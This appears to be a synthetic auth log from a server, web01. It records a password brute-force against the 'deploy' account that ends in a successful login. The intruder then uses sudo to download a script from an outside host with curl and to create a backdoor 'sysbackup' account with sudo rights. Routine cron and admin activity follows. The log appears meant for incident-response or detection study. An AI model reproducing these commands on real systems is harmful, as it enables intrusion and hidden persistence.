+2026-12-13T02:14:06.449902+00:00 web01 sshd[2318]: Failed password for deploy from 203.0.113.45 port 49597 ssh2
+2026-12-13T02:14:10.947395+00:00 web01 sshd[2321]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:14:12.465395+00:00 web01 sshd[2321]: Failed password for deploy from 203.0.113.45 port 36602 ssh2
+2026-12-13T02:14:13.947395+00:00 web01 sshd[2321]: Connection closed by authenticating user deploy 203.0.113.45 port 36602 [preauth]
+2026-12-13T02:14:18.600445+00:00 web01 sshd[2325]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:14:20.145445+00:00 web01 sshd[2325]: Failed password for deploy from 203.0.113.45 port 50100 ssh2
+2026-12-13T02:14:25.851492+00:00 web01 sshd[2332]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:14:28.010492+00:00 web01 sshd[2332]: Failed password for deploy from 203.0.113.45 port 63855 ssh2
+2026-12-13T02:14:30.089691+00:00 web01 sshd[2341]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:14:31.734691+00:00 web01 sshd[2341]: Failed password for deploy from 203.0.113.45 port 36876 ssh2
+2026-12-13T02:14:33.089691+00:00 web01 sshd[2341]: Connection closed by authenticating user deploy 203.0.113.45 port 36876 [preauth]
+2026-12-13T02:14:37.325498+00:00 web01 sshd[2347]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:14:38.867498+00:00 web01 sshd[2347]: Failed password for deploy from 203.0.113.45 port 47133 ssh2
+2026-12-13T02:14:45.942577+00:00 web01 sshd[2351]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:14:47.741577+00:00 web01 sshd[2351]: Failed password for deploy from 203.0.113.45 port 40630 ssh2
+2026-12-13T02:14:51.374575+00:00 web01 sshd[2360]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:14:53.011575+00:00 web01 sshd[2360]: Failed password for deploy from 203.0.113.45 port 48715 ssh2
+2026-12-13T02:14:54.374575+00:00 web01 sshd[2360]: Connection closed by authenticating user deploy 203.0.113.45 port 48715 [preauth]
+2026-12-13T02:14:58.888467+00:00 web01 sshd[2364]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:15:01.008467+00:00 web01 sshd[2364]: Failed password for deploy from 203.0.113.45 port 30619 ssh2
+2026-12-13T02:15:05.851578+00:00 web01 sshd[2371]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:15:08.141578+00:00 web01 sshd[2371]: Failed password for deploy from 203.0.113.45 port 53308 ssh2
+2026-12-13T02:15:13.030946+00:00 web01 sshd[2374]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:15:14.713946+00:00 web01 sshd[2374]: Failed password for deploy from 203.0.113.45 port 63829 ssh2
+2026-12-13T02:15:16.030946+00:00 web01 sshd[2374]: Connection closed by authenticating user deploy 203.0.113.45 port 63829 [preauth]
+2026-12-13T02:15:19.171901+00:00 web01 sshd[2383]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:15:20.700901+00:00 web01 sshd[2383]: Failed password for deploy from 203.0.113.45 port 39486 ssh2
+2026-12-13T02:15:23.882809+00:00 web01 sshd[2392]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:15:25.765809+00:00 web01 sshd[2392]: Failed password for deploy from 203.0.113.45 port 30130 ssh2
+2026-12-13T02:15:27.226693+00:00 web01 sshd[2398]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:15:29.270693+00:00 web01 sshd[2398]: Failed password for deploy from 203.0.113.45 port 49834 ssh2
+2026-12-13T02:15:30.226693+00:00 web01 sshd[2398]: Connection closed by authenticating user deploy 203.0.113.45 port 49834 [preauth]
+2026-12-13T02:15:32.111431+00:00 web01 sshd[2402]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:15:33.945431+00:00 web01 sshd[2402]: Failed password for deploy from 203.0.113.45 port 38291 ssh2
+2026-12-13T02:15:39.399715+00:00 web01 sshd[2404]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:15:41.167715+00:00 web01 sshd[2404]: Failed password for deploy from 203.0.113.45 port 34792 ssh2
+2026-12-13T02:15:47.364693+00:00 web01 sshd[2409]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:15:49.349693+00:00 web01 sshd[2409]: Failed password for deploy from 203.0.113.45 port 37703 ssh2
+2026-12-13T02:15:50.364693+00:00 web01 sshd[2409]: Connection closed by authenticating user deploy 203.0.113.45 port 37703 [preauth]
+2026-12-13T02:16:00.582581+00:00 web01 sshd[2411]: Accepted password for deploy from 203.0.113.45 port 52811 ssh2
+2026-12-13T02:16:00.594581+00:00 web01 sshd[2411]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by deploy(uid=0)
+2026-12-13T02:16:00.622581+00:00 web01 systemd-logind[812]: New session 7 of user deploy.
+2026-12-13T02:17:01.901775+00:00 web01 CRON[1817]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T02:17:02.035775+00:00 web01 CRON[1817]: pam_unix(cron:session): session closed for user root
+2026-12-13T02:17:15.544154+00:00 web01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/id
+2026-12-13T02:17:15.547154+00:00 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1001)
+2026-12-13T02:17:16.111154+00:00 web01 sudo: pam_unix(sudo:session): session closed for user root
+2026-12-13T02:18:20.716737+00:00 web01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -s http://198.51.100.77/update.sh -o /tmp/update.sh
+2026-12-13T02:18:20.719737+00:00 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1001)
+2026-12-13T02:18:21.515737+00:00 web01 sudo: pam_unix(sudo:session): session closed for user root
+2026-12-13T02:19:10.361883+00:00 web01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/useradd -m -s /bin/bash sysbackup
+2026-12-13T02:19:10.364883+00:00 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1001)
+2026-12-13T02:19:10.411883+00:00 web01 useradd[2425]: new group: name=sysbackup, GID=1003
+2026-12-13T02:19:10.421883+00:00 web01 useradd[2425]: new user: name=sysbackup, UID=1003, GID=1003, home=/home/sysbackup, shell=/bin/bash, from=/dev/pts/1
+2026-12-13T02:19:10.631883+00:00 web01 sudo: pam_unix(sudo:session): session closed for user root
+2026-12-13T02:19:50.816889+00:00 web01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo sysbackup
+2026-12-13T02:19:50.819889+00:00 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1001)
+2026-12-13T02:19:50.856889+00:00 web01 usermod[2427]: add 'sysbackup' to group 'sudo'
+2026-12-13T02:19:50.861889+00:00 web01 usermod[2427]: add 'sysbackup' to shadow group 'sudo'
+2026-12-13T02:19:51.522889+00:00 web01 sudo: pam_unix(sudo:session): session closed for user root
+2026-12-13T02:20:22.815751+00:00 web01 passwd[2432]: pam_unix(passwd:chauthtok): password changed for sysbackup
+2026-12-13T02:24:31.278191+00:00 web01 sshd[2411]: Received disconnect from 203.0.113.45 port 52811:11: disconnected by user
+2026-12-13T02:24:31.280191+00:00 web01 sshd[2411]: Disconnected from user deploy 203.0.113.45 port 52811
+2026-12-13T02:24:31.282191+00:00 web01 sshd[2411]: pam_unix(sshd:session): session closed for user deploy
+2026-12-13T02:24:31.308191+00:00 web01 systemd-logind[812]: Session 7 logged out. Waiting for processes to exit.
+2026-12-13T03:17:01.938273+00:00 web01 CRON[1826]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T03:17:02.173273+00:00 web01 CRON[1826]: pam_unix(cron:session): session closed for user root
+2026-12-13T04:17:01.821426+00:00 web01 CRON[1835]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T04:17:02.215426+00:00 web01 CRON[1835]: pam_unix(cron:session): session closed for user root
+2026-12-13T05:17:01.814295+00:00 web01 CRON[1843]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T05:17:02.134295+00:00 web01 CRON[1843]: pam_unix(cron:session): session closed for user root
+2026-12-13T06:17:01.462521+00:00 web01 CRON[1847]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T06:17:01.483521+00:00 web01 CRON[1847]: pam_unix(cron:session): session closed for user root
+2026-12-13T06:54:00.308673+00:00 web01 sshd[1977]: Received disconnect from 192.0.2.222 port 30607:11: Bye Bye [preauth]
+2026-12-13T06:54:00.313673+00:00 web01 sshd[1977]: Disconnected from authenticating user root 192.0.2.222 port 30607 [preauth]
+2026-12-13T07:17:01.644039+00:00 web01 CRON[1849]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T07:17:01.720039+00:00 web01 CRON[1849]: pam_unix(cron:session): session closed for user root
+2026-12-13T08:17:01.301193+00:00 web01 CRON[1851]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T08:17:01.551193+00:00 web01 CRON[1851]: pam_unix(cron:session): session closed for user root
+2026-12-13T08:31:48.694270+00:00 web01 sshd[2436]: Accepted publickey for sysadmin from 10.10.20.15 port 52758 ssh2: ED25519 SHA256:k3Zr9QeVvLx0aN7wF2tGmB5yH8cJ1dS6pU4oE9iRqTs
+2026-12-13T08:31:48.709270+00:00 web01 sshd[2436]: pam_unix(sshd:session): session opened for user sysadmin(uid=1000) by sysadmin(uid=0)
+2026-12-13T08:32:32.340789+00:00 web01 sudo:   sysadmin : TTY=pts/0 ; PWD=/home/sysadmin ; USER=root ; COMMAND=/usr/bin/apt update
+2026-12-13T08:32:32.343789+00:00 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by sysadmin(uid=1000)
+2026-12-13T08:32:41.340789+00:00 web01 sudo: pam_unix(sudo:session): session closed for user root
+2026-12-13T08:43:48.694270+00:00 web01 sshd[2436]: pam_unix(sshd:session): session closed for user sysadmin
+2026-12-13T09:17:01.012046+00:00 web01 CRON[1859]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T09:17:01.379046+00:00 web01 CRON[1859]: pam_unix(cron:session): session closed for user root
+2026-12-13T10:17:01.329497+00:00 web01 CRON[1863]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T10:17:01.552497+00:00 web01 CRON[1863]: pam_unix(cron:session): session closed for user root
+2026-12-13T11:17:01.263730+00:00 web01 CRON[1869]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T11:17:01.465730+00:00 web01 CRON[1869]: pam_unix(cron:session): session closed for user root
+2026-12-13T12:17:01.844246+00:00 web01 CRON[1876]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T12:17:02.126246+00:00 web01 CRON[1876]: pam_unix(cron:session): session closed for user root
+2026-12-13T13:17:01.668695+00:00 web01 CRON[1878]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T13:17:02.058695+00:00 web01 CRON[1878]: pam_unix(cron:session): session closed for user root
+2026-12-13T14:17:01.356929+00:00 web01 CRON[1880]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T14:17:01.661929+00:00 web01 CRON[1880]: pam_unix(cron:session): session closed for user root
+2026-12-13T14:20:00.591396+00:00 web01 sshd[1942]: Received disconnect from 192.0.2.247 port 63616:11: Bye Bye [preauth]
+2026-12-13T14:20:00.596396+00:00 web01 sshd[1942]: Disconnected from authenticating user root 192.0.2.247 port 63616 [preauth]
+2026-12-13T15:17:01.564201+00:00 web01 CRON[1885]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T15:17:01.731201+00:00 web01 CRON[1885]: pam_unix(cron:session): session closed for user root
+2026-12-13T16:02:00.149330+00:00 web01 sshd[1952]: Received disconnect from 192.0.2.133 port 37996:11: Bye Bye [preauth]
+2026-12-13T16:02:00.154330+00:00 web01 sshd[1952]: Disconnected from authenticating user root 192.0.2.133 port 37996 [preauth]
+2026-12-13T16:05:27.530864+00:00 web01 sshd[2445]: Accepted publickey for sysadmin from 10.10.20.15 port 55434 ssh2: ED25519 SHA256:k3Zr9QeVvLx0aN7wF2tGmB5yH8cJ1dS6pU4oE9iRqTs
+2026-12-13T16:05:27.545864+00:00 web01 sshd[2445]: pam_unix(sshd:session): session opened for user sysadmin(uid=1000) by sysadmin(uid=0)
+2026-12-13T16:06:11.338368+00:00 web01 sudo:   sysadmin : TTY=pts/0 ; PWD=/home/sysadmin ; USER=root ; COMMAND=/usr/bin/apt update
+2026-12-13T16:06:11.341368+00:00 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by sysadmin(uid=1000)
+2026-12-13T16:06:20.338368+00:00 web01 sudo: pam_unix(sudo:session): session closed for user root
+2026-12-13T16:17:01.479668+00:00 web01 CRON[1888]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T16:17:01.829668+00:00 web01 CRON[1888]: pam_unix(cron:session): session closed for user root
+2026-12-13T16:17:27.530864+00:00 web01 sshd[2445]: pam_unix(sshd:session): session closed for user sysadmin
+2026-12-13T16:20:00.843992+00:00 web01 sshd[1972]: Received disconnect from 192.0.2.236 port 58381:11: Bye Bye [preauth]
+2026-12-13T16:20:00.848992+00:00 web01 sshd[1972]: Disconnected from authenticating user root 192.0.2.236 port 58381 [preauth]
+2026-12-13T17:17:01.738171+00:00 web01 CRON[1893]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T17:17:01.770171+00:00 web01 CRON[1893]: pam_unix(cron:session): session closed for user root
+2026-12-13T17:40:00.844285+00:00 web01 sshd[1946]: Received disconnect from 192.0.2.16 port 38454:11: Bye Bye [preauth]
+2026-12-13T17:40:00.849285+00:00 web01 sshd[1946]: Disconnected from authenticating user root 192.0.2.16 port 38454 [preauth]
+2026-12-13T18:17:01.888976+00:00 web01 CRON[1899]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T18:17:02.094976+00:00 web01 CRON[1899]: pam_unix(cron:session): session closed for user root
+2026-12-13T19:06:00.421611+00:00 web01 sshd[1965]: Received disconnect from 192.0.2.181 port 62892:11: Bye Bye [preauth]
+2026-12-13T19:06:00.426611+00:00 web01 sshd[1965]: Disconnected from authenticating user root 192.0.2.181 port 62892 [preauth]
+2026-12-13T19:17:01.483469+00:00 web01 CRON[1906]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T19:17:01.549469+00:00 web01 CRON[1906]: pam_unix(cron:session): session closed for user root
+2026-12-13T20:17:01.418144+00:00 web01 CRON[1915]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T20:17:01.693144+00:00 web01 CRON[1915]: pam_unix(cron:session): session closed for user root
+2026-12-13T21:17:01.909351+00:00 web01 CRON[1917]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T21:17:02.146351+00:00 web01 CRON[1917]: pam_unix(cron:session): session closed for user root
+2026-12-13T21:23:00.734744+00:00 web01 sshd[1960]: Received disconnect from 192.0.2.126 port 46449:11: Bye Bye [preauth]
+2026-12-13T21:23:00.739744+00:00 web01 sshd[1960]: Disconnected from authenticating user root 192.0.2.126 port 46449 [preauth]
+2026-12-13T22:17:01.530955+00:00 web01 CRON[1925]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T22:17:01.753955+00:00 web01 CRON[1925]: pam_unix(cron:session): session closed for user root
+2026-12-13T23:17:01.961286+00:00 web01 CRON[1934]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T23:17:02.113286+00:00 web01 CRON[1934]: pam_unix(cron:session): session closed for user root
